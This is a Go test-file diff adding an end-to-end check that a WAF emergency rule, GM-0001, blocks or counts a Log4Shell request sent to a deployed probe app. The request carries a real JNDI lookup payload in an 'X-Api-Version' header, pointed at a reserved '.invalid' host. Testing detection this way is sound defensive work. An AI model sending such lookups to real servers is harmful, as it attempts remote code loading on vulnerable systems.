@@ -1,6 +1,8 @@
 package journeys
 
 import (
+	"fmt"
+	"net/http"
 	"slices"
 	"strings"
 	"testing"
@@ -15,12 +17,16 @@ import (
 func TestEdgeWAFEmergencyRules(t *testing.T) {
 	tg := needs(t, tierFull, true)
 	t.Parallel()
-	slug := tg.app(t, "waf-emergency")
+	slug, base := tg.deployProbe(t, "waf-emergency")
 	s := newStory(t)
 
+	listDoc := func(t *testing.T) map[string]any {
+		t.Helper()
+		return object(t, tg.ok(t, time.Minute, "edge", "rule", "emergency", "list", "--app", slug).stdout)
+	}
 	list := func(t *testing.T) (rules []map[string]any, exclusions []string) {
 		t.Helper()
-		doc := object(t, tg.ok(t, time.Minute, "edge", "rule", "emergency", "list", "--app", slug).stdout)
+		doc := listDoc(t)
 		if raw, ok := field(doc, "rules").([]any); ok {
 			for _, r := range raw {
 				if m, ok := r.(map[string]any); ok {
@@ -57,6 +63,37 @@ func TestEdgeWAFEmergencyRules(t *testing.T) {
 		if len(rules) > 0 {
 			rule = str(rules[0], "id")
 		}
+	})
+	// A Log4Shell lookup in a header matches GM-0001 when Gregale runs it:
+	// in observe the request is served and the match is counted on the
+	// app's list; in block it gets 403.
+	s.check("match_counted", func(t *testing.T) {
+		rules, _ := list(t)
+		i := slices.IndexFunc(rules, func(r map[string]any) bool { return str(r, "id") == "GM-0001" })
+		if i < 0 {
+			t.Skip("Gregale does not run GM-0001 now")
+		}
+		mode := str(rules[i], "mode")
+		res := fetch(http.MethodGet, base+"/", map[string]string{"X-Api-Version": "${jndi:ldap://e2e.invalid/a}"})
+		if res.err != nil {
+			t.Fatalf("exploit request: %v", res.err)
+		}
+		if want := mode == "block"; (res.status == http.StatusForbidden) != want {
+			t.Fatalf("GM-0001 in %s: exploit request got %d", mode, res.status)
+		}
+		eventually(t, "GM-0001 match counted", 3*time.Minute, 10*time.Second, func() (bool, string) {
+			doc := listDoc(t)
+			if m := str(doc, "matches"); m != "observed" {
+				t.Skipf("match counts are %q on this deployment", m)
+			}
+			for _, r := range field(doc, "rules").([]any) {
+				if m, ok := r.(map[string]any); ok && str(m, "id") == "GM-0001" {
+					n := num(m, "observed") + num(m, "blocked")
+					return n > 0, fmt.Sprintf("observed=%v blocked=%v", field(m, "observed"), field(m, "blocked"))
+				}
+			}
+			return false, "GM-0001 not listed"
+		})
 	})
 	s.check("unknown_rule_refused", func(t *testing.T) {
 		res := tg.run(t, time.Minute, "edge", "rule", "emergency", "disable", "GM-9999", "--app", slug)
